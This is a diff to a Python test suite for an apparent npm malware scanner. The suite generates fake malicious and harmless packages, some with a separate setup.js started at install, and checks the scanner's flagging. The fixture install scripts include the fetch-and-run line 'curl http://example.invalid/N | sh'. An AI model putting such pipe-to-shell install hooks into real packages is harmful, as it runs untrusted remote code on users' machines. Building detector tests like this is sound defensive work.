@@ -55,14 +55,26 @@ def code(draw, bad):
     return "\n".join(draw.choice(kinds) % draw.randrange(100) for _ in range(draw.randrange(6, 30))) + "\n"
 
 
+def starts_code(path):
+    """Returns whether the invented package at path starts a file of its own at install: every fourth one does."""
+    return int(os.path.basename(path).split("@")[0].rsplit("-", 1)[1]) % 4 == 3
+
+
 def make_sets(root, count, seed):
-    """Writes count malware packages and count harmless ones below root, each with a script that npm would start."""
+    """
+    Writes count malware packages and count harmless ones below root, each with a script that npm would start. Every fourth
+    starts setup.js, and then the main file of the malware ones is as harmless as that of the others.
+    """
     for side, bad in (("bad", True), ("good", False)):
         draw = random.Random("%s %s" % (seed, side))
         for i in range(count):
             folder = os.path.join(root, side, "%s-%d@1.0.%d" % (side, i, i % 3))
-            write(os.path.join(folder, "index.js"), code(draw, bad))
+            starts = starts_code(folder)
+            write(os.path.join(folder, "index.js"), code(draw, bad and not starts))
             script = "curl http://example.invalid/%d | sh" % i if bad else "node-gyp rebuild --jobs %d" % i
+            if starts:
+                script = "node setup.js"
+                write(os.path.join(folder, "setup.js"), code(draw, bad))
             write(os.path.join(folder, "package.json"), json.dumps({"name": "%s-%d" % (side, i), "scripts": {"install": script}}))
 
 
@@ -153,9 +165,25 @@ def views(program, root):
         check(flagged(found, bad) >= 19 and flagged(found, good) <= 1,
               "%s: %d of 20 new malware flagged, %d of 20 new harmless" % (view, flagged(found, bad), flagged(found, good)))
         check(all(r["mode"] == "light" and r["score"] is None and len(r["model"]) == 33 for r in found.values()), "%s: reports name the mode and both files" % view)
-        scripts = sum(found[os.path.basename(p)]["script_model"]["flagged"] for p in bad)
-        check(scripts >= 19, "%s: install commands are judged too, %d of 20" % (view, scripts))
+        reports = {starts: [found[os.path.basename(p)] for p in bad if starts_code(p) == starts] for starts in (True, False)}
+        scripts = sum(r["script_model"]["flagged"] for r in reports[False])
+        check(scripts >= 14, "%s: install commands are judged too, %d of 15" % (view, scripts))
+        started = sum(r["started_code"]["flagged"] for r in reports[True])
+        check(started >= 4 and all(r["started_code"]["file"] == "setup.js" for r in reports[True]),
+              "%s: code that is started at install is judged apart, %d of 5" % (view, started))
+        check(all(r["started_code"]["score"] is None and not r["started_code"]["flagged"] and "file" not in r["started_code"]
+                  for r in reports[False]), "%s: a package that starts no file has no score for that" % view)
     check(scan(program, pair("ast"), bad)[0].keys() == scan(program, pair("ast")[::-1], bad)[0].keys(), "the two files can be named in any order")
+    hidden = made("hidden")
+    for path in bad:
+        if not starts_code(path):
+            with open(os.path.join(path, "index.js")) as f:
+                write(os.path.join(hidden, os.path.basename(path), "index.js"), f.read())
+            write(os.path.join(hidden, os.path.basename(path), "setup.js"), "console.log('thank you');\n")
+            write(os.path.join(hidden, os.path.basename(path), "package.json"), json.dumps({"scripts": {"install": "node setup.js"}}))
+    found, _ = scan(program, pair("ast"), packages(WORK, "hidden"))
+    check(len(found) == 15 and sum(r["count_flagged"] for r in found.values()) >= 14,
+          "a harmless install script does not hide bad code elsewhere, %d of 15 flagged" % sum(r["count_flagged"] for r in found.values()))
     done = run(program, "scan", "--mode", "light", "--model", pair("ast")[0], "--model", pair("raw")[1], bad[0])
     check(done.returncode == 1 and "different ways" in done.stderr, "files of different views are refused")
 
